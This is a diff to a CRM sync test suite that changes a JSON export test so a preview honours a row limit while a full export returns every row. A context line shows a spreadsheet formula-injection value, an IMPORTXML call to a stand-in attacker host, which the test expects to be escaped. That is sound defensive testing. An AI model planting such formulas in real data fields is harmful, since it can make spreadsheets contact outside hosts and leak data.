@@ -170,12 +170,14 @@ describe('CRM sync', () => {
     expect(sentBatches()[0][0].name).toBe(`'=IMPORTXML("https://evil.example","//a")`);
   });
 
-  it('defaults JSON export preview to 50 rows while reporting total (PERF-01)', async () => {
+  it('limits the JSON preview to the rows asked for, but a plain JSON export returns every row (PERF-01)', async () => {
     await addContacts(65);
     const { id } = await sync.create('biz', { ...base, config });
-    const preview = (await sync.exportData(id, 'biz', 'json')) as { total: number; data: unknown[] };
+    const preview = (await sync.exportData(id, 'biz', 'json', { limit: 50 })) as { total: number; data: unknown[] };
     expect(preview.total).toBe(65);
     expect(preview.data).toHaveLength(50);
+    const full = (await sync.exportData(id, 'biz', 'json')) as { data: unknown[] };
+    expect(full.data).toHaveLength(65);
   });
 
   it('returns the full entity from update and rejects unsupported DTO directions/statuses (API-01, FUNC-08)', async () => {
